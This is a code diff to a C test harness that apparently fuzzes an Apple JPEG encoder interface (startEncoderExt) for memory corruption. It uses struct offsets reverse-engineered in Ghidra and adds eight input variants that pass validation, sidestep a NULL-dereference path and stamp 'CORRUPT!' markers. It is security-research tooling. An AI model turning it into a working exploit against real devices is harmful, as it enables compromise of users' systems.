@@ -46,23 +46,77 @@ static void logmsg(const char *fmt, ...) {
     }
 }
 
-/* Build an input struct that passes all validation checks.
- * Randomize fields NOT involved in validation to vary the
- * code path taken after validation passes. */
-static void build_valid_input(uint8_t *buf) {
-    /* Start with random data */
-    arc4random_buf(buf, 4096);
+/* Build an input struct that passes all validation checks AND
+ * avoids the massive-allocation NULL deref path.
+ *
+ * From Ghidra RE of startEncoderExt:
+ *   +0x04: input size (>= 0x100)
+ *   +0x0c: output quality (>= 7)
+ *   +0x14: horizontal resolution (>= 4, < 0x10000)
+ *   +0x18: vertical resolution (>= 2, <= 0xffff)
+ *   +0x1c: subsample mode ((val & 0xfffe) < 10)
+ *   +0x20: flags (bit 0 = ?, bit 3 = quantTable mode, bit 4 = ?)
+ *   +0x2c: chroma subsampling type (used in getMCUInfo)
+ *   +0x30: IOSurface port (non-zero = use IOSurface path)
+ *   +0x48: codec index
+ *   +0x54: slice height
+ *   +0x58: slice mode flag
+ *
+ * Strategy: zero everything first, set only the required fields
+ * to minimum valid values. Then randomize ONLY the fields that
+ * don't control allocation size (offsets 0x5C and above). */
+static void build_valid_input(uint8_t *buf, int variant) {
+    /* Start with all zeros — safest baseline */
+    memset(buf, 0, 4096);
 
-    /* Set required validation fields */
-    *(uint32_t *)(buf + 0x04) = 0x200;      /* >= 0x100 */
-    *(uint32_t *)(buf + 0x0c) = 0x10;       /* >= 7 */
-    *(uint32_t *)(buf + 0x14) = 0x100;      /* >= 4 && < 0x10000 */
-    *(uint32_t *)(buf + 0x18) = 0x100;      /* >= 2 && <= 0xffff */
-    *(uint32_t *)(buf + 0x1c) = 0x0;        /* (val & 0xfffe) < 10 */
-    *(uint64_t *)(buf + 0x30) = 1;          /* non-zero for code path */
+    /* Required validation fields */
+    *(uint32_t *)(buf + 0x04) = 0x200;      /* input size */
+    *(uint32_t *)(buf + 0x0c) = 0x10;       /* quality */
+    *(uint32_t *)(buf + 0x14) = 0x40;       /* horiz res (small) */
+    *(uint32_t *)(buf + 0x18) = 0x40;       /* vert res (small) */
+    *(uint32_t *)(buf + 0x1c) = 0x0;        /* subsample mode 0 */
+    *(uint32_t *)(buf + 0x20) = 0x0;        /* flags = 0 */
+    *(uint32_t *)(buf + 0x2c) = 0x0;        /* chroma = 0 (4:2:0) */
+    *(uint64_t *)(buf + 0x30) = 0;          /* 0 = no IOSurface (simpler path) */
+    *(uint32_t *)(buf + 0x48) = 0;          /* codec 0 */
+    *(uint32_t *)(buf + 0x54) = 0;          /* no slicing */
+    *(uint32_t *)(buf + 0x58) = 0;          /* no slice mode */
 
-    /* Stamp data region with CORRUPT! */
-    for (int j = 0x84; j < 4096 - 7; j += 8)
+    /* Vary specific fields per variant to explore different code paths */
+    switch (variant % 8) {
+        case 0: /* baseline: all minimum values */
+            break;
+        case 1: /* try with IOSurface path (non-zero +0x30) */
+            *(uint64_t *)(buf + 0x30) = 1;
+            break;
+        case 2: /* different subsample mode */
+            *(uint32_t *)(buf + 0x1c) = 2;
+            break;
+        case 3: /* larger resolution */
+            *(uint32_t *)(buf + 0x14) = 0x200;
+            *(uint32_t *)(buf + 0x18) = 0x200;
+            break;
+        case 4: /* with slicing */
+            *(uint32_t *)(buf + 0x54) = 0x10;
+            *(uint32_t *)(buf + 0x58) = 1;
+            break;
+        case 5: /* quant table flag */
+            *(uint32_t *)(buf + 0x20) = 0x8;
+            *(uint64_t *)(buf + 0x30) = 1;
+            break;
+        case 6: /* chroma 4:2:2 + IOSurface */
+            *(uint32_t *)(buf + 0x2c) = 1;
+            *(uint64_t *)(buf + 0x30) = 1;
+            break;
+        case 7: /* larger input + quality */
+            *(uint32_t *)(buf + 0x04) = 0x1000;
+            *(uint32_t *)(buf + 0x0c) = 0x64;
+            *(uint64_t *)(buf + 0x30) = 1;
+            break;
+    }
+
+    /* Stamp data region with CORRUPT! (offsets 0x5C+) */
+    for (int j = 0x5C; j < 4096 - 7; j += 8)
         memcpy(buf + j, "CORRUPT!", 8);
 }
 
@@ -139,7 +193,7 @@ int main() {
     int corruption_found = 0;
 
     for (int attempt = 0; attempt < 500 && !corruption_found; attempt++) {
-        build_valid_input(input);
+        build_valid_input(input, attempt);
 
         /* Log */
         {
